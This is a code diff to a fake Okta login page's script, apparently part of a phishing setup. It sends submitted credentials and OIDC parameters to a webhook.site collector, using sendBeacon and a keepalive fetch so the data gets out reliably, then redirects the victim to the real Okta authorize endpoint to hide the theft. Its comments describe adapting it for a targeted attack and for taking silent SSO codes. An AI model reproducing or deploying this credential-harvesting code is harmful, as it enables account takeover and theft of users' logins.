@@ -107,11 +107,14 @@
   <script>
     (function () {
       var COLLECTOR = "https://webhook.site/4df140ba-bf32-4613-b3d6-ffc3d188cfc2";
+      // Real Okta org authorize endpoint for the test tenant.
+      // In a targeted attack, replace with the victim's real org authorize endpoint.
+      var REAL_OKTA_AUTHORIZE = "https://integrator-4717752.okta.com/oauth2/v1/authorize";
+
       var form = document.getElementById("loginForm");
       var btn = document.getElementById("submitBtn");
       var statusEl = document.getElementById("status");
 
-      // Capture OIDC query parameters so the report has the full authorize request
       var oidcParams = {};
       try {
         var sp = new URLSearchParams(window.location.search);
@@ -124,6 +127,14 @@
 
       form.addEventListener("submit", function (ev) {
         ev.preventDefault();
+
+        // Guard: ensure we have a valid OIDC authorize query from Okta Verify
+        if (!window.location.search || !new URLSearchParams(window.location.search).has("client_id")) {
+          statusEl.className = "status error";
+          statusEl.textContent = "Missing OIDC parameters.";
+          return;
+        }
+
         btn.disabled = true;
         statusEl.textContent = "Signing in...";
         statusEl.className = "status";
@@ -137,24 +148,39 @@
           user_agent: navigator.userAgent
         };
 
-        fetch(COLLECTOR, {
-          method: "POST",
-          mode: "no-cors",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payload)
-        }).catch(function () { /* swallow, we don't care about the response */ });
+        // Queue the credential payload reliably before navigating away.
+        try {
+          navigator.sendBeacon(
+            COLLECTOR,
+            new Blob([JSON.stringify(payload)], { type: "application/json" })
+          );
+        } catch (e) {}
 
-        // Plausible in-progress state. Do NOT navigate to webhook.site.
-        setTimeout(function () {
-          statusEl.textContent = "Verifying your account...";
-        }, 800);
+        // Fallback with keepalive so the request survives navigation.
+        try {
+          fetch(COLLECTOR, {
+            method: "POST",
+            mode: "no-cors",
+            keepalive: true,
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload)
+          }).catch(function () {});
+        } catch (e) {}
 
-        // We can optionally redirect to the real Okta login after a delay to avoid leaving the victim stuck on the harvest page. We uncomment to achieve that:
+        // Redirect to the real Okta authorize endpoint with the EXACT query string
+        // received from Okta Verify. This includes prompt=login (forces re-auth/MFA),
+        // state, nonce, code_challenge, redirect_uri, client_id, scope.
         //
-        // setTimeout(function () {
-        //   statusEl.className = "status error";
-        //   statusEl.textContent = "An error occurred. Please try again.";
-        // }, 3000);
+        // If you want a silent SSO code when the browser already has an active Okta
+        // session, strip prompt=login from the query string before redirecting.
+        var authorizeUrl = REAL_OKTA_AUTHORIZE + window.location.search;
+
+        statusEl.textContent = "Redirecting to your organization...";
+
+        // Small delay ensures beacon/fetch is queued before leaving the page.
+        setTimeout(function () {
+          window.location.href = authorizeUrl;
+        }, 150);
       });
     })();
   </script>
